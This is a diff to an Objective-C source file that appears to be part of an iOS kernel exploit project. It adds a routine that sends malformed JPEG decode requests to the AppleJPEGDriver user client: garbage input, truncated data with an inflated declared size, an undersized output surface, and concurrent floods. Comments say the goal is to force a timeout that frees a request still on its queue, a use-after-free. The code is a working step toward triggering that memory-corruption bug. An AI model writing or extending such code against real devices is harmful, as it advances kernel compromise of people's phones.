@@ -1876,6 +1876,176 @@ NSString *ModJPEGUAF(void) {
 // asyncToken != 0 returns kr=0, so the sync path validates something the async
 // path does not.  This isolates that variable: same struct, asyncToken 0 vs
 // non-zero, then one field at a time.
+// ---- hunt the decode that never completes ----------------------------------
+// The sync probe showed sel=1 with asyncToken=0 answers kr=0 in 0 ms for
+// almost every field combination, so a working sync decode is in hand.  But
+// the UAF needs a decode that TIMES OUT: the timeout path is what calls
+// pool_free() without dequeuing (req+0x78), and that is the only place the
+// JpegRequest is freed while its queue node is still live.
+//
+// (The async path does not free it at all - it leaks a retain, which is a
+// different bug and produces no UAF.)
+//
+// So: make the hardware decode unable to finish.  Candidates are a source
+// surface that is not really a JPEG, a JPEG truncated at various offsets, a
+// declared input size far larger than the data actually present, a destination
+// surface too small for the output, and enough concurrent sync decodes to
+// saturate the codec pool.  Each call is timed, because a stall shows up as a
+// call that takes ~10 s instead of 0 ms.
+NSString *ModJPEGStallHunt(void) {
+    NSMutableString *out = [NSMutableString string];
+    io_connect_t c = 0;
+    int r = openUserClient("AppleJPEGDriver", 0, &c);
+    if (r != 0) { [out appendFormat:@"AppleJPEGDriver: not openable (kr=%#x)\n", r]; return out; }
+
+    void (^call)(const char *, JPEGIOStruct) = ^(const char *label, JPEGIOStruct in) {
+        JPEGIOStruct o; size_t os = sizeof o;
+        uint64_t t0 = clock_gettime_nsec_np(CLOCK_MONOTONIC);
+        kern_return_t kr = IOConnectCallStructMethod(c, 1, &in, sizeof in, &o, &os);
+        uint64_t dt = clock_gettime_nsec_np(CLOCK_MONOTONIC) - t0;
+        [out appendFormat:@"%-44s kr=%#x %6llu ms\n", label, kr,
+            (unsigned long long)(dt / 1000000ULL)];
+    };
+
+    NSData *jbig = nil;
+    const uint32_t sizes[] = {64, 512, 1024, 2048};
+    for (int i = 0; i < 4; i++) {
+        uint32_t W = sizes[i], H = sizes[i];
+        UIGraphicsBeginImageContext(CGSizeMake(W, H));
+        [[UIColor redColor] setFill];
+        UIRectFill(CGRectMake(0, 0, W, H));
+        UIImage *im = UIGraphicsGetImageFromCurrentImageContext();
+        UIGraphicsEndImageContext();
+        NSData *j = UIImageJPEGRepresentation(im, 0.9);
+        if (!j) continue;
+        IOSurfaceRef s = jpegMakeSrc(j), d = jpegMakeDst(W, H);
+        if (!s || !d) { if (s) CFRelease(s); if (d) CFRelease(d); continue; }
+        JPEGIOStruct in; memset(&in, 0, sizeof in);
+        in.sourceID = IOSurfaceGetID(s); in.destID = IOSurfaceGetID(d);
+        in.width = W; in.height = H; in.outWidth = W; in.outHeight = H;
+        in.subsampling = 3; in.inSize = (uint32_t)j.length;
+        in.outSize = W * H * 4;
+        call([[NSString stringWithFormat:@"real JPEG %ux%u (%lu B)", W, H,
+               (unsigned long)j.length] UTF8String], in);
+        if (i == 3) jbig = j;
+        CFRelease(s); CFRelease(d);
+    }
+    if (!jbig) { IOServiceClose(c); [out appendString:@"no large JPEG - done\n"]; return out; }
+
+    // 2. garbage source
+    {
+        size_t n = (jbig.length + 0x3FFF) & ~0x3FFFUL;
+        NSDictionary *props = @{
+            (id)kIOSurfaceWidth: @(n), (id)kIOSurfaceHeight: @1,
+            (id)kIOSurfaceBytesPerElement: @1, (id)kIOSurfacePixelFormat: @0x20202020};
+        IOSurfaceRef s = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+        IOSurfaceRef d = jpegMakeDst(2048, 2048);
+        if (s && d) {
+            IOSurfaceLock(s, 0, NULL);
+            memset(IOSurfaceGetBaseAddress(s), 0x41, jbig.length);
+            IOSurfaceUnlock(s, 0, NULL);
+            JPEGIOStruct in; memset(&in, 0, sizeof in);
+            in.sourceID = IOSurfaceGetID(s); in.destID = IOSurfaceGetID(d);
+            in.width = 2048; in.height = 2048; in.outWidth = 2048; in.outHeight = 2048;
+            in.subsampling = 3; in.inSize = (uint32_t)jbig.length;
+            in.outSize = 2048 * 2048 * 4;
+            call("garbage source (0x41 fill)", in);
+        }
+        if (s) CFRelease(s);
+        if (d) CFRelease(d);
+    }
+
+    // 3. truncated JPEGs, declaring the full size
+    {
+        const double fracs[] = {0.5, 0.25, 0.1, 0.02};
+        for (int i = 0; i < 4; i++) {
+            size_t cut = (size_t)(jbig.length * fracs[i]);
+            if (cut < 16) continue;
+            size_t n = (jbig.length + 0x3FFF) & ~0x3FFFUL;
+            NSDictionary *props = @{
+                (id)kIOSurfaceWidth: @(n), (id)kIOSurfaceHeight: @1,
+                (id)kIOSurfaceBytesPerElement: @1, (id)kIOSurfacePixelFormat: @0x20202020};
+            IOSurfaceRef s = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+            IOSurfaceRef d = jpegMakeDst(2048, 2048);
+            if (s && d) {
+                IOSurfaceLock(s, 0, NULL);
+                memcpy(IOSurfaceGetBaseAddress(s), jbig.bytes, cut);
+                IOSurfaceUnlock(s, 0, NULL);
+                JPEGIOStruct in; memset(&in, 0, sizeof in);
+                in.sourceID = IOSurfaceGetID(s); in.destID = IOSurfaceGetID(d);
+                in.width = 2048; in.height = 2048; in.outWidth = 2048; in.outHeight = 2048;
+                in.subsampling = 3;
+                in.inSize = (uint32_t)jbig.length;   // declare MORE than present
+                in.outSize = 2048 * 2048 * 4;
+                call([[NSString stringWithFormat:@"truncated %.0f%% (declared %lu)",
+                       fracs[i] * 100, (unsigned long)jbig.length] UTF8String], in);
+            }
+            if (s) CFRelease(s);
+            if (d) CFRelease(d);
+        }
+    }
+
+    // 4. dest surface too small for the output
+    {
+        IOSurfaceRef s = jpegMakeSrc(jbig);
+        IOSurfaceRef d = jpegMakeDst(16, 16);
+        if (s && d) {
+            JPEGIOStruct in; memset(&in, 0, sizeof in);
+            in.sourceID = IOSurfaceGetID(s); in.destID = IOSurfaceGetID(d);
+            in.width = 2048; in.height = 2048; in.outWidth = 2048; in.outHeight = 2048;
+            in.subsampling = 3; in.inSize = (uint32_t)jbig.length;
+            in.outSize = 2048 * 2048 * 4;
+            call("dest 16x16 for a 2048x2048 decode", in);
+        }
+        if (s) CFRelease(s);
+        if (d) CFRelease(d);
+    }
+
+    // 5. concurrent sync decodes - saturate the codec pool
+    {
+        IOSurfaceRef s = jpegMakeSrc(jbig);
+        IOSurfaceRef d = jpegMakeDst(2048, 2048);
+        if (s && d) {
+            uint32_t sID = IOSurfaceGetID(s), dID = IOSurfaceGetID(d);
+            const int NT = 8, NI = 4;
+            __block int ok = 0, bad = 0;
+            __block uint64_t maxms = 0;
+            dispatch_group_t g = dispatch_group_create();
+            for (int t = 0; t < NT; t++) {
+                dispatch_group_async(g,
+                    dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+                    for (int i = 0; i < NI; i++) {
+                        JPEGIOStruct in; memset(&in, 0, sizeof in);
+                        in.sourceID = sID; in.destID = dID;
+                        in.width = 2048; in.height = 2048;
+                        in.outWidth = 2048; in.outHeight = 2048;
+                        in.subsampling = 3; in.inSize = (uint32_t)jbig.length;
+                        in.outSize = 2048 * 2048 * 4;
+                        JPEGIOStruct o; size_t os = sizeof o;
+                        uint64_t t0 = clock_gettime_nsec_np(CLOCK_MONOTONIC);
+                        kern_return_t kr = IOConnectCallStructMethod(c, 1, &in,
+                            sizeof in, &o, &os);
+                        uint64_t dt = (clock_gettime_nsec_np(CLOCK_MONOTONIC) - t0)
+                                      / 1000000ULL;
+                        if (kr == KERN_SUCCESS) __sync_fetch_and_add(&ok, 1);
+                        else __sync_fetch_and_add(&bad, 1);
+                        if (dt > maxms) __sync_fetch_and_add(&maxms, dt);
+                    }
+                });
+            }
+            dispatch_group_wait(g, dispatch_time(DISPATCH_TIME_NOW, 120 * NSEC_PER_SEC));
+            [out appendFormat:@"concurrent %d threads x %d sync decodes: ok=%d bad=%d max=%llu ms\n",
+                NT, NI, ok, bad, (unsigned long long)maxms];
+        }
+        if (s) CFRelease(s);
+        if (d) CFRelease(d);
+    }
+
+    IOServiceClose(c);
+    [out appendString:@"stall hunt done\n"];
+    return out;
+}
+
 NSString *ModJPEGSyncProbe(void) {
     NSMutableString *out = [NSMutableString string];
     io_connect_t c = 0;
@@ -2047,6 +2217,7 @@ NSString *RunKernelPath(NSString *name) {
     if ([name hasPrefix:@"jpeg abi"])            return ModJPEGABI();
     if ([name hasPrefix:@"jpeg uaf"])           return ModJPEGUAF();
     if ([name hasPrefix:@"jpeg sync"])          return ModJPEGSyncProbe();
+    if ([name hasPrefix:@"jpeg stall"])         return ModJPEGStallHunt();
     if ([name hasPrefix:@"app group"])              return ModAppGroupDiag();
     return nil;
 }
